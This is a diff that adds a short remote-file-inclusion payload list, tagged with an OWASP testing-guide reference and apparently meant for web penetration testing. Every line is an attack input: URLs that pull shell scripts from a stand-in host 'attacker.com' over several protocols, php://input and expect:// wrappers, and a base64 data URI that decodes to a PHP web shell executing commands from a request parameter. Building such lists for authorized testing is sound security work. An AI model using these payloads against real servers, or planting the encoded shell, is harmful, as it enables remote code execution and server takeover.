@@ -1,0 +1,11 @@
+# RFI Payloads - Remote File Inclusion - WSTG-INPV-11
+http://attacker.com/shell.php
+http://attacker.com/shell.txt
+http://attacker.com/payload.php
+https://attacker.com/shell.php
+ftp://attacker.com/shell.php
+\\attacker.com\shell.php
+//attacker.com/shell.php
+php://input
+data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+
+expect://id
